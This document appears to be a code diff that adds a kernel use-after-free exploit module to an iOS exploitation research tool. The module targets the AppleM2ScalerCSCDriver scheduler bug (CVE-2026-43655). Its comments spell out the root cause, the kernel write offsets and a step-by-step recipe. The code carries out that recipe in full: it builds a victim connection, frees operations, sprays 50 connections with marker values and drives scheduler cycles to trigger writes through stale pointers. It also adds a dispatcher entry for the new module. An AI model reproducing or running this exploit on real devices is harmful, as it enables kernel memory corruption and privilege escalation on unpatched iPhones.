@@ -2842,6 +2842,138 @@ NSString *ModJPEGUAF5(void) {
     return out;
 }
 
+// ---- AppleM2ScalerCSCDriver scheduler UAF (CVE-2026-43655) ------------------
+// This is the one remaining lead with an actual KERNEL WRITE in it, and it is
+// affected on this device (fixed in iOS 26.5, this is 26.2 beta 1).
+//
+// Root cause: the driver keeps scheduler state shared across ALL scaler
+// clients.  When a client's connection is closed, its per-client operation
+// storage is freed but the shared scheduler heap is not purged of that
+// client's pending entries.  A later scheduler pass then reads AND writes
+// through pointers into memory that has since been reallocated to other
+// connections.  Offsets touched through the stale pointer:
+//     operation + 0xc94   credit/marker read
+//     operation + 0xc1c   credit accounting WRITE
+//     operation + 0x1fe4  scheduler state/flag WRITE
+//
+// Recipe from the public disclosure:
+//   1. open a victim connection, create source/dest IOSurfaces
+//   2. submit a synchronous baseline scaler operation (selector 1)
+//   3. set a marker 0xDEAD0001 via selector 10 on the victim
+//   4. submit 50 asynchronous scaler operations on the victim
+//   5. IOServiceClose - frees the operation objects, stale entries remain
+//   6. open 50 spray connections, set their marker to 0xBEEF0002, submit async
+//      operations so the freed operation-pool slots get reused
+//   7. a later scheduler cycle processes the stale victim entry, which now
+//      points at memory owned by a spray connection
+//
+// SAFETY: this is expected to panic.  Everything is logged to
+// Documents/jpeguaf.log as it happens.
+NSString *ModScalerUAF(void) {
+    NSMutableString *out = [NSMutableString string];
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    const uint32_t W = 512, H = 512;
+    IOSurfaceRef src = jpegMakeDst(W, H);      // plain BGRA surface as source
+    IOSurfaceRef dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendString:@"surface creation failed\n"];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        return out;
+    }
+    uint32_t sID = IOSurfaceGetID(src), dID = IOSurfaceGetID(dst);
+    NSString *hdr = [NSString stringWithFormat:@"src=%u dst=%u %ux%u",
+                     sID, dID, W, H];
+    jpegUAFFlog(hdr); [out appendFormat:@"%@\n", hdr];
+
+    // helper: one scaler operation on a connection.
+    // IOSurfaceAcceleratorClient's operation struct is a blit descriptor; the
+    // fields we know matter are the two surface IDs and the region.
+    void (^op)(io_connect_t, uint32_t, uint32_t, uint64_t) =
+        ^(io_connect_t c, uint32_t s, uint32_t d, uint64_t token) {
+        uint8_t buf[0x100];
+        memset(buf, 0, sizeof buf);
+        *(uint32_t *)(buf + 0x00) = s;          // source surface ID
+        *(uint32_t *)(buf + 0x04) = d;          // dest surface ID
+        *(uint32_t *)(buf + 0x08) = W;          // width
+        *(uint32_t *)(buf + 0x0C) = H;          // height
+        *(uint64_t *)(buf + 0x10) = token;      // async token
+        size_t outn = sizeof buf;
+        IOConnectCallStructMethod(c, 1, buf, sizeof buf, buf, &outn);
+    };
+    // helper: set the marker (selector 10)
+    void (^marker)(io_connect_t, uint64_t) = ^(io_connect_t c, uint64_t m) {
+        uint64_t in[2] = {m, 0};
+        IOConnectCallMethod(c, 10, in, 2, NULL, 0, NULL, NULL, NULL, NULL);
+    };
+
+    const int V_OPS = 50, SPRAY = 50, SPRAY_OPS = 4;
+
+    for (int round = 0; round < 3; round++) {
+        NSString *rl = [NSString stringWithFormat:@"--- round %d ---", round];
+        jpegUAFFlog(rl); [out appendFormat:@"%@\n", rl];
+
+        // victim
+        io_connect_t v = 0;
+        int r = openUserClient("AppleM2ScalerCSCDriver", 0, &v);
+        if (r != 0) {
+            NSString *e = [NSString stringWithFormat:
+                           @"AppleM2ScalerCSCDriver: not openable (kr=%#x)", r];
+            jpegUAFFlog(e); [out appendFormat:@"%@\n", e];
+            break;
+        }
+        op(v, sID, dID, 0);                 // synchronous baseline
+        marker(v, 0xDEAD0001);              // victim marker
+        for (int i = 0; i < V_OPS; i++) op(v, sID, dID, 0x1000 + i);
+        jpegUAFFlog(@"victim loaded, closing");
+        IOServiceClose(v);                  // frees ops, stale entries remain
+
+        // spray
+        int sprayOK = 0;
+        for (int i = 0; i < SPRAY; i++) {
+            io_connect_t sc = 0;
+            if (openUserClient("AppleM2ScalerCSCDriver", 0, &sc) != 0) continue;
+            marker(sc, 0xBEEF0002);
+            for (int j = 0; j < SPRAY_OPS; j++) op(sc, sID, dID, 0x2000 + j);
+            sprayOK++;
+            IOServiceClose(sc);
+        }
+        NSString *sl = [NSString stringWithFormat:@"spray connections=%d", sprayOK];
+        jpegUAFFlog(sl); [out appendFormat:@"%@\n", sl];
+
+        // drive scheduler cycles: keep submitting operations on live
+        // connections, which is what makes the shared scheduler run
+        for (int i = 0; i < 40; i++) {
+            io_connect_t dc = 0;
+            if (openUserClient("AppleM2ScalerCSCDriver", 0, &dc) != 0) continue;
+            op(dc, sID, dID, 0x3000 + i);
+            IOServiceClose(dc);
+        }
+        jpegUAFFlog(@"scheduler cycles driven");
+
+        BOOL alive = YES;
+        {
+            io_connect_t hc = 0;
+            if (openUserClient("AppleM2ScalerCSCDriver", 0, &hc) == 0) {
+                IOServiceClose(hc);
+            } else alive = NO;
+        }
+        NSString *hl = [NSString stringWithFormat:@"driver %@",
+                        alive ? @"still openable" : @"GONE"];
+        jpegUAFFlog(hl); [out appendFormat:@"%@\n", hl];
+        if (!alive) break;
+    }
+
+    IOObjectRelease(0);
+    CFRelease(src); CFRelease(dst);
+    NSString *fin = [NSString stringWithFormat:@"scaler uaf done, log: %@",
+                     jpegUAFFile()];
+    jpegUAFFlog(fin); [out appendFormat:@"%@\n", fin];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -2897,6 +3029,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"jpeg uaf3"])          return ModJPEGUAF3();
     if ([name hasPrefix:@"jpeg uaf4"])          return ModJPEGUAF4();
     if ([name hasPrefix:@"jpeg uaf5"])          return ModJPEGUAF5();
+    if ([name hasPrefix:@"scaler uaf"])        return ModScalerUAF();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
